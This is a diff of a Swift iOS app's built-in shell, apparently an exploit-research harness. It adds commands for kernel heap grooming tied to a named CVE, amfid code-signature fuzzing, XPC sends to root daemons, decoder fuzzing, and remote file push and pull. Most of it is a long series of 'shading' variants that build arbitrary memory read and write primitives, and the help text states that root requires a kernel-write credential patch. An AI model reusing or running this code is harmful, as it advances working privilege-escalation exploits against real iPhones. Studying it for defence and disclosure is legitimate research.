@@ -32,7 +32,10 @@ import UIKit
 import CryptoKit
 import Darwin
 import IOSurface
+import Metal
 import Network
+import VideoToolbox
+import CoreMedia
 
 // MARK: - SSH constants (RFC 4253 / 4254 / RFC 8731)
 
@@ -391,16 +394,71 @@ final class BuiltinShell: ShellLike {
                             churn → re-fire); use `jrace` for full attribution
           madvprobe         §4B reclaim-primitive matrix: which madvise primitive
                             actually returns a frame while the VA stays valid
+          gcprobe [HOLD_MB] [SPRAY]
+                            §4B decisive test: is a Metal bytesNoCopy page actually
+                            FREED by munmap (free-list reachable) or WIRED (never
+                            released)? munmaps a canary-filled buffer under a live
+                            AGX mapping, drains HOLD_MB of fresh pages + SPRAY sparse
+                            page-table zones, then re-fires the device read and
+                            classifies what came back (canary=wired / pattern|zeros=
+                            released / structured=§4D HIT)
+          avcfuzz [CORPUS] [START] [COUNT] [BUDGET_S] [SETTLE_S]
+                            out-of-process AVC decode campaign: runs a corpus of
+                            one-field H.264 mutants (lab/avcfuzz.py) through
+                            VideoToolbox, classifies decode status, and checks the
+                            CrashReporter oracle through the vended descriptor. A
+                            NEW .ips report while our image list is unchanged is
+                            the hit; a bad status is NOT. Writes avcfuzz.log.
           tracetail [N]     last N lines of the crash-surviving race trace
           reuseprobe [FREE] [SCAN]
                             §4B recycling depth: release FREE canary frames, then
                             fault SCAN frames and report the first index the
                             canary comes back at (how deep our frames sit)
+          vtjpeg            lead C: does an app JPEG reach the kernel
+                            AppleJPEGDriver decode path through VideoToolbox?
+                            builds a 16x16 JPEG format description, decodes it
+                            via VTDecompressionSession, and diffs loaded images
+                            to place the decode in-process or out-of-process.
+                            The VT userland client is JPEGH1.videodecoder, whose
+                            helper calls IOConnectCallStructMethod(sel 7 =
+                            startDecoder2024, 3488 B struct) — kext/kernel code.
           sysctl NAME       read a sysctl value
+          daemons [root|reach|KW]
+                            inventory the launchd job table from the readable
+                            plists: each job's UserName + program. `root` lists
+                            uid-0 jobs; `reach` also bootstrap_look_up2's every
+                            root job's MachServices from THIS sandbox (the
+                            reachability half of the root-attack-surface audit)
+          amfid [mode]      root code-signing parser probe: build a container
+                            dylib with a mutated code-signature SuperBlob and
+                            dlopen it, so the kernel hands the bytes to amfid
+                            (uid 0, auto-triggered). modes: control|empty|count|
+                            count2|badoff|badlen|slots|trunc|typecount|noident,
+                            rich, reqdepth <N>, load <name>, raw <hex>,
+                            fuzz <N> [seed]
           selftest          in-app console bridge health check (safe, read-only)
           dyld [FILTER...]  loaded-image inventory (default: metal/compil/gpu/agx/llvm)
                             answers 'does this work happen in MY process?' — the
                             check that invalidated the Metal compiler as a foothold
+          decmpfs [sub]     CVE-2026-113910 chunked-zlib sweep: Step-0 xattr
+                            gate, then the 8-configuration chunk sweep from
+                            Documents/decmpfs_vectors (read-only, classified);
+                            sub: log [N] tail the sweep journal, vectors list
+                            what loadVectors() sees, repeat [N] [cfg...] run
+                            configs N times, saving raw read-backs to
+                            Documents/decmpfs_reads, groom [N] spray the
+                            kernel heap (xattr + mach ports) before each
+                            produce=0 read to test attacker influence,
+                            groom-ports [N] free pointer-rich mach messages
+                            (ipc_kmsg port descriptors) before each read
+          appendfile N B64  append base64 to Documents/N (dirs auto-created);
+                            the chunked half of a remote file push
+          readfile N [OFF] [LEN]
+                            print base64 of Documents/N (or absolute path)
+                            starting at OFF for LEN bytes; binary-safe pull
+          peekmem HEX [NQ] read NQ 8-byte words at HEX (own address space,
+                            vm_read_overwrite; unreadable -> kr=code). Sees
+                            the shared cache: landed writes are visible
           fdleak [PATH] [PROBE...]
                             CVE-2026-112706 path: ask
                             com.apple.coremedia.mediaplaybackd.bytestream.xpc to
@@ -408,6 +466,11 @@ final class BuiltinShell: ShellLike {
                             and vend back the descriptor. Runs the control (our
                             own open(), must be EPERM) first, then the handshake,
                             then boundary probes.
+          xpcsend SVC [K=V...]
+                            send one XPC dictionary to mach service SVC and
+                            classify the reply (invalid/timeout/dictionary/error).
+                            The delivery half of the root-surface audit: a
+                            resolvable name is not the same as an accepted send.
           env | echo ...    environment / echo
           exit              close the channel
         Root (uid 0) requires stage C's kernel-write ucred patch.
@@ -534,6 +597,7 @@ final class BuiltinShell: ShellLike {
         case "ls": out = cmdLS(args: Array(parts.dropFirst()))
         case "cat": cmdCat(args: Array(parts.dropFirst())); return
         case "ps": out = cmdPS()
+        case "daemons": out = cmdDaemons(Array(parts.dropFirst()))
         case "ent": out = cmdEntitlements()
         case "probe": out = cmdProbe(args: Array(parts.dropFirst()))
         case "surfoext": out = cmdProbe(args: ["-surfoext"])
@@ -541,31 +605,69 @@ final class BuiltinShell: ShellLike {
         case "ave": out = cmdAVE(args: Array(parts.dropFirst()))
         case "jpeg": out = cmdJPEG(args: Array(parts.dropFirst()))
         case "ioscall": out = cmdIOSCall(args: Array(parts.dropFirst()))
+        case "ioscensus": out = cmdIOSCensus(args: Array(parts.dropFirst()))
+        case "iosclirace": out = cmdIOSCliRace(args: Array(parts.dropFirst()))
         case "iosrace": out = cmdIOSRace(args: Array(parts.dropFirst()))
         case "metalfuzz": out = cmdMetalFuzz(args: Array(parts.dropFirst()))
         case "metalblit": out = cmdMetalBlit(args: Array(parts.dropFirst()))
         case "agxfuzz": out = cmdAGXFuzz(args: Array(parts.dropFirst()))
         case "svclookup": out = cmdSvcLookup(args: Array(parts.dropFirst()))
+        case "amfid":
+            let rest = Array(parts.dropFirst())
+            if rest.first == "fuzz" {
+                out = AmfidProbe.fuzz(count: rest.count > 1 ? (Int(rest[1]) ?? 64) : 64,
+                                      seed: rest.count > 2 ? (UInt64(rest[2], radix: 16) ?? 0) : 0)
+                    .joined(separator: "\n") + "\n"
+            } else {
+                out = AmfidProbe.run(mode: rest.first ?? "control",
+                                     arg: rest.count > 1 ? rest[1] : nil)
+            }
         case "fontprobe": out = cmdFontProbe(args: Array(parts.dropFirst()))
         case "mtshader": out = cmdMTShader(args: Array(parts.dropFirst()))
         case "mtfuzz": out = cmdMTFuzz(args: Array(parts.dropFirst()))
         case "dyld": out = cmdDyld(args: Array(parts.dropFirst()))
         case "fdleak": out = cmdFdLeak(args: Array(parts.dropFirst()))
+        case "xpcsend": out = cmdXPCSend(args: Array(parts.dropFirst()))
+        case "decmpfs": out = cmdDecmpfs(args: Array(parts.dropFirst()))
+        case "appendfile": out = cmdAppendFile(args: Array(parts.dropFirst()))
         case "cmop": out = cmdCMOp(args: Array(parts.dropFirst()))
         case "cmsweep": out = cmdCMSweep(args: Array(parts.dropFirst()))
         case "cmraw": out = cmdCMRaw(args: Array(parts.dropFirst()))
         case "cmkey": out = cmdCMKey(args: Array(parts.dropFirst()))
         case "writefile": out = cmdWriteFile(args: Array(parts.dropFirst()))
+        case "readfile": out = cmdReadFile(args: Array(parts.dropFirst()))
+        case "statfile": out = cmdStatFile(args: Array(parts.dropFirst()))
+        case "peekmem": out = cmdPeekMem(args: Array(parts.dropFirst()))
+        case "cgbias": out = cmdCGBias(args: Array(parts.dropFirst()))
+        case "shading": out = cmdShading(args: Array(parts.dropFirst()))
         case "docdir": out = cmdDocDir(Array(parts.dropFirst()))
         case "pdfdraw": out = cmdPDFDraw(args: Array(parts.dropFirst()))
         case "pdfpreview": out = cmdPDFPreview(args: Array(parts.dropFirst()))
         case "qltest": out = cmdQLTest(args: Array(parts.dropFirst()))
-        case "vtprobe": out = VTProbe.run(slices: parts.count > 1 ? (Int(parts[1]) ?? 1) : 1)
-            .joined(separator: "\n") + "\n"
+        case "vtprobe":
+            out = VTProbe.run(slices: parts.count > 1 ? (Int(parts[1]) ?? 1) : 1)
+                .joined(separator: "\n") + "\n"
+        case "vtprobe-ext":
+            out = VTProbe.runAnnexB(relPath: parts.count > 1 ? parts[1] : "")
+                .joined(separator: "\n") + "\n"
+        case "vtjpeg":
+            out = VTProbe.runJPEG().joined(separator: "\n") + "\n"
+        case "avread":
+            out = VTProbe.runAVRead(relPath: parts.count > 1 ? parts[1] : "",
+                                    native: parts.count > 2 && parts[2] == "native")
+                .joined(separator: "\n") + "\n"
+        case "avplay":
+            out = VTProbe.runAVPlay(relPath: parts.count > 1 ? parts[1] : "")
+                .joined(separator: "\n") + "\n"
+        case "avthumb":
+            out = VTProbe.runAVThumb(relPath: parts.count > 1 ? parts[1] : "")
+                .joined(separator: "\n") + "\n"
         case "fuzzsvc": out = cmdFuzzSvc(args: Array(parts.dropFirst()))
         case "jrace": out = cmdJRace(args: Array(parts.dropFirst()))
         case "bgrace": out = cmdBGRace(args: Array(parts.dropFirst()))
         case "madvprobe": out = cmdMadvProbe(args: Array(parts.dropFirst()))
+        case "gcprobe": out = cmdGCProbe(args: Array(parts.dropFirst()))
+        case "avcfuzz": out = cmdAVCFuzz(args: Array(parts.dropFirst()))
         case "tracetail": out = cmdTraceTail(args: Array(parts.dropFirst()))
         case "reuseprobe": out = cmdReuseProbe(args: Array(parts.dropFirst()))
         case "selftest": out = cmdSelfTest()
@@ -610,6 +712,453 @@ final class BuiltinShell: ShellLike {
             research milestone (§4E), not a flag we can flip from userspace.
             """
             .appending("\n")
+    }
+
+    /// peekmem HEXADDR [NQWORDS] — read NQWORDS 8-byte words at HEXADDR in
+    /// this process's address space via vm_read_overwrite (a bad address
+    /// returns a kern return code instead of crashing the app). The shared
+    /// cache — including its dyld-dirtied rw- pages — is mapped in every
+    /// process, so a landed out-of-process write is visible here.
+    private func cmdPeekMem(args: [String]) -> String {
+        guard let first = args.first else {
+            return "usage: peekmem HEXADDR [NQWORDS (1..32, default 2)]\n"
+        }
+        let hex = first.lowercased().hasPrefix("0x") ? String(first.dropFirst(2)) : first
+        guard let addr = UInt64(hex, radix: 16) else {
+            return "peekmem: bad address: \(first)\n"
+        }
+        let n = args.count > 1 ? (UInt64(args[1]) ?? 2) : 2
+        let words = min(max(n, 1), 32)
+        var lines: [String] = []
+        var cur = addr
+        for _ in 0..<words {
+            var buf = [UInt64](repeating: 0, count: 1)
+            var outSize: vm_size_t = 0
+            let kr = buf.withUnsafeMutableBytes { raw -> kern_return_t in
+                vm_read_overwrite(mach_task_self_, vm_address_t(cur), 8,
+                                  vm_address_t(UInt(bitPattern: raw.baseAddress)),
+                                  &outSize)
+            }
+            if kr != KERN_SUCCESS {
+                lines.append(String(format: "%012llx: UNREADABLE kr=%d\n", cur, kr))
+                break
+            }
+            lines.append(String(format: "%012llx: %016llx\n", cur, buf[0]))
+            cur += 8
+        }
+        return lines.joined()
+    }
+
+    /// cgbias — print THIS process's view of the shared-cache slide by
+    /// dlsym'ing a known CoreGraphics symbol (unslid 0x183c43f34 on the
+    /// 24A446 cache). If different processes report different biases on
+    /// one boot, the cache slide is per-process and cross-process address
+    /// math must use each side's own bias.
+    private func cmdCGBias(args: [String]) -> String {
+        let h = dlopen("/System/Library/Frameworks/CoreGraphics.framework/CoreGraphics", RTLD_LAZY)
+        guard let h = h else {
+            return "cgbias: dlopen CoreGraphics failed: " +
+                   String(cString: dlerror()) + "\n"
+        }
+        guard let p = dlsym(h, "CGColorSpaceCreateDeviceGray") else {
+            return "cgbias: dlsym failed: " + String(cString: dlerror()) + "\n"
+        }
+        let runtime = UInt64(UInt(bitPattern: p))
+        let unslid: UInt64 = 0x183c43f34
+        let slide = runtime - unslid
+        return String(format: "cgsym runtime %#llx unslid %#llx -> slide %#llx (delta %#llx)\n",
+                      runtime, unslid, slide, runtime - unslid)
+    }
+
+    /// shading — CVE-2026-112611 app-driven probe loop (see ShadingSelftest.swift).
+    ///   shading [BASEHEX] [COUNT] [BASESLOT] [R] [PAD] [nosave]
+    /// Defaults: BASESLOT=93 (in-process map), COUNT=3, R=95, PAD=100.
+    private func cmdShading(args: [String]) -> String {
+        func hex(_ s: String) -> UInt64? {
+            UInt64(s.lowercased().hasPrefix("0x") ? String(s.dropFirst(2)) : s,
+                   radix: 16)
+        }
+        if args.first == "sent" {
+            let r = args.count > 1 ? (Int(args[1]) ?? 96) : 96
+            let top = args.count > 2 ? (Int(args[2]) ?? 95) : 95
+            return ShadingSelftest.runSentinel(r: r, topSlot: top)
+        }
+        if args.first == "rd" {
+            // shading rd <ABSOLUTEHEX>            — read *(ABS) via the
+            //                                        fault-address channel
+            // shading rd rel <+/-OFFSETHEX>        — read *(fp+OFFSET); OFFSET
+            //                                        is fp-relative, e.g. -0x2f8
+            // Both self-calibrate the draw fp from an in-band trap, so no
+            // stale absolute from a previous (different-thread) command.
+            if args.count > 1, args[1] == "rel" {
+                let raw = args.count > 2 ? args[2] : "0"
+                let neg = raw.hasPrefix("-")
+                let mag = hex(neg ? String(raw.dropFirst()) : raw) ?? 0
+                let off = neg ? -Int64(bitPattern: mag) : Int64(bitPattern: mag)
+                return ShadingSelftest.runReadSelf(target: UInt64(bitPattern: off),
+                                                   relative: true)
+            }
+            guard args.count > 1, let t = hex(args[1]) else {
+                return "usage: shading rd <ABSOLUTEHEX> | shading rd rel <+/-OFFSETHEX>\n"
+            }
+            return ShadingSelftest.runReadSelf(target: t, relative: false)
+        }
+        if args.first == "fm" {
+            guard args.count > 1, let target = hex(args[1]) else {
+                return "usage: shading fm TARGETHEX [COUNT] [FPOFFHEX]\n"
+            }
+            let count: UInt64 = args.count > 2 ? (UInt64(args[2]) ?? 3) : 3
+            let off: UInt64 = args.count > 3 ? (hex(args[3]) ?? 0x840) : 0x840
+            return ShadingSelftest.runFakeMesh(readTarget: target, count: count,
+                                               fpOff: off)
+        }
+        if args.first == "fm3" || args.first == "fm4" || args.first == "fm5" {
+            // fm3 M T [C]: fm map + fm2 marker extras, fm-verified records.
+            // fm4 M T [C]: same but records value = slot(60) (fm2-style).
+            // fm5 M T [S] [B]: same but out[60..62] = slot(36) (fm2 src-window
+            //                  ptrs); optional snapshot dollar: S=1 stores the
+            //                  post-draw frame scan (write-field diffing).
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0) : 0
+            let t: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0) : 0
+            let s = args.count > 3 && args[3] == "1"
+            let b: UInt64 = args.count > 4 ? (hex(args[4]) ?? 3) : 3
+            return ShadingSelftest.runFakeMesh3(
+                marker: m, readTarget: t, count: 3,
+                recordsSlot60: args.first == "fm4",
+                srcSlot36: args.first == "fm5",
+                bound: b, snap: s)
+        }
+        if args.first == "fm2" {
+            // fm2 [MARKERHEX] [BOUNDHEX] — bound sweeps mesh+0x48 per fire
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x0000414243444546)
+                                           : 0x0000414243444546
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            return ShadingSelftest.runFM2Write(marker: m, bound: b)
+        }
+        if args.first == "fm9" {
+            // fm9 [BOUNDHEX] [SPANHEX] [FPOFFHEX] — frame scan: every out-slot
+            // gets a unique searchable value (V_k = 0x1000+k), the draw runs
+            // with the fault trap, and the journaled frame dump maps out[k] to
+            // its real fp-relative address.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x101) : 0x101
+            let s: Int    = args.count > 2 ? Int(hex(args[2]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 3 ? (hex(args[3]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: o,
+                                               spanBytes: s,
+                                               scanMode: true)
+        }
+        if args.first == "fm17" {
+            // fm17 REL — span-start discriminator: out[45..50]=0x1000,
+            // out[51]=0xdeadbeef, records=fp+REL. far=0x1000 => span 0 runs;
+            // far=0xdeadbeef => the loop starts at span 2.
+            let rel: Int64 = args.count > 1 ? (Int64(args[1]) ?? 0) : 0
+            return ShadingSelftest.runFM2Write(bound: 0x101, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, recordsPtrRel: rel,
+                                               probe2: true)
+        }
+        if args.first == "fm18" {
+            // fm18 MARKER [BOUND] [SCALE] [PTRSCALE] [BASE] [CAP] — write-side probe.
+            // records = out[36] (fp-relative, the raw path), so the fill gives
+            // src[j] = BASE + SCALE*out[36+j]. With MARKER set to the address of
+            // a *mapped* slot that itself holds MARKER, every copy loads from a
+            // live page, so the 0x30-byte vertex store at mesh1 + 72*vertex
+            // really lands. A later peekmem at fp-0x5a0 reads the write back,
+            // and which vertices carry it says where the loop started.
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x414243444546) : 0x414243444546
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 3) : 3
+            let sc: UInt64 = args.count > 3 ? (hex(args[3]) ?? 1) : 1
+            let ps: UInt64 = args.count > 4 ? (hex(args[4]) ?? 7) : 7
+            let bs: UInt64 = args.count > 5 ? (hex(args[5]) ?? 0) : 0
+            let cap: Int   = args.count > 6 ? Int(hex(args[6]) ?? 0) : 0
+            return ShadingSelftest.runFM2Write(marker: m, bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: ps, meshScale: sc,
+                                               meshBase: bs, recordsPtrRel: -760,
+                                               capBytes: cap)
+        }
+        if args.first == "fmw" {
+            // fmw probe [BOUND]        — zero-dword write to a pattern heap buffer
+            // fmw <TARGET> [BOUND]     — zero-dword write to absolute TARGET
+            // Surviving-write attempt: scale=0 makes every phase-2 copy source
+            // the same mapped base, so the records read-walk cannot fault; the
+            // span store base is out[95], so with a small BOUND the loop performs
+            // `str wzr,[out95+0xc+16*span]` without running off the frame.
+            var target: UInt64 = 0
+            var probe = false
+            var bi = 1
+            if args.count > 1, args[1] == "probe" { probe = true; bi = 2 }
+            else { target = hex(args.count > 1 ? args[1] : "0") ?? 0 }
+            let b: UInt64 = args.count > bi ? (hex(args[bi]) ?? 3) : 3
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0xbe0,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 1,
+                                               meshScale: 0, meshBase: 0x1934241a4,
+                                               recordsPtrRel: -0x2f8,
+                                               paramsBase: probe ? nil : (target &- 0xc),
+                                               probeWrite: probe, probeOff: 0xc)
+        }
+        if args.first == "fmx" {
+            // fmx [BOUND] [RECVAL] — fault at the FIRST phase-2 read
+            // (span 0, vertex 0) by making record[0] point at RECVAL
+            // (default 0, unmapped). Only span-0's `str wzr,[x22,#0xc]` and
+            // record-index stores have run, so the fault-time FRAME shows
+            // whether those writes already hit the out[] control slots.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 1) : 1
+            let rv: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0) : 0
+            var vals = [UInt64](repeating: 0x1934241a4, count: 9)
+            vals[0] = rv
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0xbe0,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7,
+                                               meshScale: 1, meshBase: 0,
+                                               recordsPtrRel: -760,
+                                               recordVals: vals)
+        }
+        if args.first == "fm21" {
+            // fm21 V [BOUND] [CAP]        — plant out[95] = absolute V.
+            // fm21 rel OFF [BOUND] [CAP]  — plant out[95] = leak + OFF, so the
+            //   span-write target is correct for the live launch (no stale
+            //   absolute from a previous launch). If the span store base is
+            //   out[95], the fault/write address is V + 0xc + 16*span; a mapped
+            //   V turns `str wzr,[x22,#0xc]` into a real 4-byte zero write at V.
+            var pb: UInt64? = nil
+            var pbr: Int64? = nil
+            var probe = false
+            var bi = 2
+            if args.count > 1, args[1] == "rel" {
+                let raw = args.count > 2 ? args[2] : "0"
+                let neg = raw.hasPrefix("-")
+                let mag = hex(neg ? String(raw.dropFirst()) : raw) ?? 0
+                pbr = neg ? -Int64(bitPattern: mag) : Int64(bitPattern: mag)
+                bi = 3
+            } else if args.count > 1, args[1] == "probe" {
+                // fm21 probe [BOUND] [CAP] — pattern-fill a heap buffer, plant
+                // out[95] = probeAddr-0xc, and read the buffer back after the
+                // fault: the low 4 bytes of probe[0], probe[2], probe[4], ...
+                // must be zeroed by the real span store.
+                probe = true
+            } else {
+                pb = args.count > 1 ? (hex(args[1]) ?? 0) : 0
+            }
+            let b: UInt64 = args.count > bi ? (hex(args[bi]) ?? 0x101) : 0x101
+            let cap: Int   = args.count > bi + 1 ? Int(hex(args[bi + 1]) ?? 0) : 0
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0xbe0,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7,
+                                               meshScale: 1, meshBase: 0,
+                                               recordsPtrRel: -760,
+                                               recordVals: (3...11).map { _ in 0x1934241a4 },
+                                               capBytes: cap, paramsBase: pb,
+                                               paramsBaseRel: pbr,
+                                               probeWrite: probe)
+        }
+        if args.first == "fm20" {
+            // fm20 [BOUND] [CAP] [R0..R8] — explicit per-record sources. Each
+            // Ri is the i-th entry of the records array at out[36], so the fill
+            // computes src[i] = Ri and vertex 3*span+i copies from exactly that
+            // address. All-zero Ri makes src[i] = 0, which faults the copy at
+            // that vertex with far=0: a per-vertex "did we get here" probe.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 4) : 4
+            let cap: Int   = args.count > 2 ? Int(hex(args[2]) ?? 0) : 0
+            let vals: [UInt64] = (3...11).map { i in
+                args.count > i ? (hex(args[i]) ?? 0) : 0
+            }
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7,
+                                               meshScale: 1, meshBase: 0,
+                                               recordsPtrRel: -760,
+                                               recordVals: vals,
+                                               capBytes: cap)
+        }
+        if args.first == "fm19" {
+            // fm19 [BOUND] [SCALE] [CAP] — record-index ramp. out[36+i] holds
+            // 0x1934241a4 + 8i (nine mapped code addresses, all distinct), so
+            // every vertex payload names the records[] index that produced it.
+            // One fire therefore maps the whole fill->copy->vertex chain.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 4) : 4
+            let sc: UInt64 = args.count > 2 ? (hex(args[2]) ?? 1) : 1
+            let cap: Int   = args.count > 3 ? Int(hex(args[3]) ?? 0) : 0
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, rampMarkers: true,
+                                               meshScale: sc,
+                                               meshBase: 0, recordsPtrRel: -760,
+                                               capBytes: cap)
+        }
+        if args.first == "fmr" {
+            // fmr <+/-OFFSETHEX> — self-consistent arbitrary-qword read on the
+            // validated runFM2Write frame (leak→draw fp = 0xbd0 on this build).
+            // [mesh+0x50] = fp+OFFSET, so records[6] = *(fp+OFFSET+0x30) is read
+            // and dereferenced: `far` *is* the qword at fp+OFFSET+0x30. OFFSET is
+            // signed and fp-relative, so it survives the per-command thread-stack
+            // move that defeats the absolute fm16 form.
+            let raw = args.count > 1 ? args[1] : "0"
+            let neg = raw.hasPrefix("-")
+            let mag = hex(neg ? String(raw.dropFirst()) : raw) ?? 0
+            let rel = neg ? -Int64(bitPattern: mag) : Int64(bitPattern: mag)
+            return ShadingSelftest.runFM2Write(marker: 0x0000414243444546,
+                                               bound: 0x101, paramsSlot: 85,
+                                               count: 3, fpOff: 0xbe0,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, meshScale: 1,
+                                               recordsPtrRel: rel)
+        }
+        if args.first == "fm16" {
+            // fm16 ADDR [BOUND] — absolute-address read: [mesh+0x50]=ADDR, so
+            // far = *(ADDR + 0x30) (index 6).
+            let a: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0) : 0
+            let bd: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let sc: UInt64 = args.count > 3 ? (hex(args[3]) ?? 1) : 1
+            return ShadingSelftest.runFM2Write(bound: bd, paramsSlot: 85,
+                                               count: 1, fpOff: 0xbe0,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, meshScale: sc,
+                                               recordsPtr: a)
+        }
+        if args.first == "fm15" {
+            // fm15 REL [BOUND] — two-level read: [mesh+0x50] = fp+REL, so the
+            // copy loop's src = *(fp+REL + 8*i) for record index i. The fault
+            // time `far` is the qword stored at the target, which both
+            // demonstrates an arbitrary read and pins down the surviving loop
+            // index (REL=-0x2c8: marker => index 0, 1.0 => index 6).
+            let rel: Int64 = args.count > 1 ? (Int64(args[1]) ?? 0) : 0
+            let bd: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            // SCALE makes the src address = scale * qword: any value > 2^31
+            // times 2^16 lands outside the 47-bit user VA, so a mapped
+            // pointer still faults and `far >> shift` recovers it exactly.
+            let sc: UInt64 = args.count > 3 ? (hex(args[3]) ?? 1) : 1
+            return ShadingSelftest.runFM2Write(bound: bd, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, meshScale: sc,
+                                               recordsPtrRel: rel)
+        }
+        if args.first == "fm14" {
+            // fm14 SCALE BASE BOUND RECSLOT [PTRSCALE] [FPOFF] — override mesh
+            // field values so the phase-2 src arithmetic is measured, not
+            // assumed. Records array is out[60..69] (all 7*slot(36) plants).
+            let sc: UInt64 = args.count > 1 ? (hex(args[1]) ?? 1) : 1
+            let bs: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0) : 0
+            let bd: UInt64 = args.count > 3 ? (hex(args[3]) ?? 0x101) : 0x101
+            let rs: Int    = args.count > 4 ? Int(hex(args[4]) ?? 60) : 60
+            let ps: UInt64 = args.count > 5 ? (hex(args[5]) ?? 7) : 7
+            let o: UInt64  = args.count > 6 ? (hex(args[6]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(bound: bd, paramsSlot: 85,
+                                               count: 1, fpOff: o,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: ps, meshScale: sc,
+                                               meshBase: bs, recordsSlot: rs)
+        }
+        if args.first == "fm13" {
+            // fm13 [VARIANT] [BOUND] [COUNT] [SPAN] [FPOFF] — ramp-shape probe.
+            // out[60] is a small unmapped pointer, so a fault == "phase 2 ran";
+            // the variant only changes how the nine out[36..44] values vary.
+            let v: Int    = args.count > 1 ? Int(hex(args[1]) ?? 0) : 0
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 3 ? Int(hex(args[3]) ?? 1) : 1
+            let s: Int    = args.count > 4 ? Int(hex(args[4]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 5 ? (hex(args[5]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o,
+                                               spanBytes: s, safeRecords: true,
+                                               ptrScale: 7, rampCode: v)
+        }
+        if args.first == "fm12" {
+            // fm12 [N] [BOUND] [COUNT] [SPAN] [FPOFF] — N of the nine
+            // out[36..44] slots carry the marker, the rest graded magnitudes.
+            // Threshold search for "phase 2 runs and reads the aliased
+            // records array".
+            let n: Int    = args.count > 1 ? Int(hex(args[1]) ?? 9) : 9
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 3 ? Int(hex(args[3]) ?? 1) : 1
+            let s: Int    = args.count > 4 ? Int(hex(args[4]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 5 ? (hex(args[5]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o,
+                                               spanBytes: s, safeRecords: true,
+                                               ptrScale: 7, gradeMode: true,
+                                               markerCount: n)
+        }
+        if args.first == "fm11" {
+            // fm11 [BOUND] [COUNT] [SPAN] [FPOFF] — graded-magnitude probe:
+            // nine values of increasing size in out[36..44], dumped at the
+            // fault, to locate the divide-by-7 stage in the decode pipeline.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 2 ? Int(hex(args[2]) ?? 1) : 1
+            let s: Int    = args.count > 3 ? Int(hex(args[3]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 4 ? (hex(args[4]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o,
+                                               spanBytes: s, safeRecords: true,
+                                               ptrScale: 7, gradeMode: true)
+        }
+        if args.first == "fm10" {
+            // fm10 [MARKER] [BOUND] [COUNT] [SPAN] [FPOFF] — fm8 with the
+            // pointer plants scaled by 7 (7*X decodes to X in the divided
+            // array), so the copy loop's src values are the intended
+            // addresses instead of X/7.
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x414243444546) : 0x414243444546
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 3 ? Int(hex(args[3]) ?? 1) : 1
+            let s: Int    = args.count > 4 ? Int(hex(args[4]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 5 ? (hex(args[5]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(marker: m, bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o,
+                                               spanBytes: s, safeRecords: true,
+                                               ptrScale: 7)
+        }
+        if args.first == "fm8" {
+            // fm8 [MARKERHEX] [BOUNDHEX] [COUNT] [SPANHEX] — fm6 with
+            // records[3..7] pointed at the mapped src window so a render that
+            // overshoots the count slot still survives and journals a snapshot.
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x0000414243444546)
+                                           : 0x0000414243444546
